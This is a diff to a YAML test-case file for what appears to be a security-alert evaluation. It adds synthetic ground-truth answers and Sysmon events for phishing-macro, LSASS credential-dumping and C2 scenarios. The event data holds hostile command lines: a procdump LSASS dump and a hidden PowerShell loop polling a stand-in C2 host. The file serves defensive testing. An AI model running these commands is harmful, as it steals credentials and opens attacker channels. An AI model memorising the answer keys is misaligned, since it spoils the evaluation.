@@ -99,6 +99,22 @@ cases:
       ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
       User: LAB\jdoe
     corrects: [FS-PS-01, FS-PS-02, FS-PS-03, FS-MISS-04]
+    ground_truth:
+      source: synthetic scenario
+      statement: >-
+        In this scenario, jdoe opened a macro document from a phishing email.
+        The macro started hidden PowerShell with an encoded command (it decodes
+        to "IEX (New-Object Net.WebClient)") that downloaded and ran a payload:
+        user execution of a malicious file (T1204.002), PowerShell (T1059.001)
+        and an obfuscated command (T1027).
+      corroborating_events:
+        - EventID: 3
+          Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+          DestinationIp: 198.51.100.10
+          DestinationPort: 443
+        - EventID: 11
+          Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+          TargetFilename: C:\Users\jdoe\AppData\Local\Temp\upd.exe
 
   # ------------------------------------------------------------------
   # 2. Misleading names
@@ -201,6 +217,21 @@ cases:
       TargetImage: C:\Windows\System32\lsass.exe
       User: LAB\adm-it01
     corrects: [FS-NAME-01, FS-NAME-02, FS-NAME-03, FS-NAME-04]
+    ground_truth:
+      source: synthetic scenario
+      statement: >-
+        In this scenario, the adm-it01 account was compromised and used to
+        dump LSASS (PID 624) through the comsvcs.dll MiniDump export, signed
+        binary proxy execution with rundll32 (T1218.011) for credential
+        dumping (T1003.001). No IT task in the scenario dumps LSASS.
+      corroborating_events:
+        - EventID: 10
+          SourceImage: C:\Windows\System32\rundll32.exe
+          TargetImage: C:\Windows\System32\lsass.exe
+          GrantedAccess: "0x1FFFFF"
+        - EventID: 11
+          Image: C:\Windows\System32\rundll32.exe
+          TargetFilename: C:\Users\Public\out.dmp
 
   # ------------------------------------------------------------------
   # 3. Missing indicators
@@ -303,6 +334,20 @@ cases:
       GrantedAccess: "0x1010"
       CallTrace: C:\Windows\SYSTEM32\ntdll.dll+9d4c4|C:\Windows\System32\dbghelp.dll+1b2a3
     corrects: [FS-MISS-01, FS-MISS-05]
+    ground_truth:
+      source: synthetic scenario
+      statement: >-
+        In this scenario, an attacker dropped procdump64.exe in
+        C:\Users\Public and used it to write a full memory dump of LSASS to
+        disk: credential dumping from LSASS memory (T1003.001).
+      corroborating_events:
+        - EventID: 1
+          Image: C:\Users\Public\procdump64.exe
+          CommandLine: procdump64.exe -accepteula -ma lsass.exe C:\Users\Public\l.dmp
+          ParentImage: C:\Windows\System32\cmd.exe
+        - EventID: 11
+          Image: C:\Users\Public\procdump64.exe
+          TargetFilename: C:\Users\Public\l.dmp
 
   - id: FS-MISS-C2
     category: control
@@ -317,3 +362,39 @@ cases:
       DestinationPort: 443
       DestinationHostname: cdn-update-check.example.net
     corrects: [FS-MISS-02, FS-MISS-03]
+    ground_truth:
+      source: synthetic scenario
+      statement: >-
+        The single alert connection does not prove C2 on its own. In this
+        scenario, cmd.exe copied powershell.exe to C:\Users\Public, started it
+        hidden with a polling loop, and that copy then connected to
+        cdn-update-check.example.net every 60 seconds for two hours (about
+        120 connections, three are shown). The domain is the attacker's C2
+        server in the scenario, so web-protocol C2 (T1071.001) is the ground
+        truth. Only the `alert` event is sent to the retriever.
+      corroborating_events:
+        - EventID: 11
+          Image: C:\Windows\System32\cmd.exe
+          TargetFilename: C:\Users\Public\powershell.exe
+        - EventID: 1
+          Image: C:\Users\Public\powershell.exe
+          CommandLine: >-
+            powershell.exe -NoProfile -WindowStyle Hidden -Command "while($true)
+            {Invoke-WebRequest https://cdn-update-check.example.net/c; Start-Sleep 60}"
+          ParentImage: C:\Windows\System32\cmd.exe
+          User: LAB\jdoe
+        - EventID: 3
+          Image: C:\Users\Public\powershell.exe
+          DestinationIp: 198.51.100.23
+          DestinationPort: 443
+          UtcTime: "2026-10-14 09:01:00"
+        - EventID: 3
+          Image: C:\Users\Public\powershell.exe
+          DestinationIp: 198.51.100.23
+          DestinationPort: 443
+          UtcTime: "2026-10-14 09:02:00"
+        - EventID: 3
+          Image: C:\Users\Public\powershell.exe
+          DestinationIp: 198.51.100.23
+          DestinationPort: 443
+          UtcTime: "2026-10-14 09:03:00"
